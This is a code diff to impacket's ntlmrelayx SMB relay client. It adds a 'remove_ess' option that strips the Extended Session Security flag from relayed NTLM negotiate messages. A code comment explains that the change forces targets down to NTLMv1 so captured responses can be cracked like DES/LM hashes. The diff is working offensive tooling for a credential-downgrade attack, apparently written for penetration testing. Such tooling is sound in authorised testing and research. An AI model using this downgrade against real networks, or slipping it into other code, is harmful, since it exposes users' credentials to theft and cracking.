@@ -32,7 +32,7 @@ from impacket.examples.ntlmrelayx.clients import ProtocolClient
 from impacket.examples.ntlmrelayx.servers.socksserver import KEEP_ALIVE_TIMER
 from impacket.nt_errors import STATUS_SUCCESS, STATUS_ACCESS_DENIED, STATUS_LOGON_FAILURE
 from impacket.ntlm import NTLMAuthNegotiate, NTLMSSP_NEGOTIATE_ALWAYS_SIGN, NTLMAuthChallenge, NTLMAuthChallengeResponse, \
-    generateEncryptedSessionKey, hmac_md5
+    NTLMSSP_NEGOTIATE_EXTENDED_SESSIONSECURITY, generateEncryptedSessionKey, hmac_md5
 from impacket.smb import SMB, NewSMBPacket, SMBCommand, SMBSessionSetupAndX_Extended_Parameters, \
     SMBSessionSetupAndX_Extended_Data, SMBSessionSetupAndX_Extended_Response_Data, \
     SMBSessionSetupAndX_Extended_Response_Parameters, SMBSessionSetupAndX_Data, SMBSessionSetupAndX_Parameters
@@ -368,6 +368,14 @@ class SMBRelayClient(ProtocolClient):
                 negoMessage['flags'] ^= NTLMSSP_NEGOTIATE_KEY_EXCH
             if negoMessage['flags'] & NTLMSSP_NEGOTIATE_VERSION == NTLMSSP_NEGOTIATE_VERSION:
                 negoMessage['flags'] ^= NTLMSSP_NEGOTIATE_VERSION
+
+        # Drop Extended Session Security so the target falls back to plain NTLMv1, whose
+        # response can be cracked as a DES/LM-style hash (e.g. with Responder --disable-ess
+        # or Outflank's NTLMRain). This only has an effect when the relayed client is willing
+        # to negotiate NTLMv1 at all; the target may still require NTLMv2/ESS and refuse.
+        if self.serverConfig.remove_ess:
+            if negoMessage['flags'] & NTLMSSP_NEGOTIATE_EXTENDED_SESSIONSECURITY == NTLMSSP_NEGOTIATE_EXTENDED_SESSIONSECURITY:
+                negoMessage['flags'] ^= NTLMSSP_NEGOTIATE_EXTENDED_SESSIONSECURITY
 
         negotiateMessage = negoMessage.getData()
 
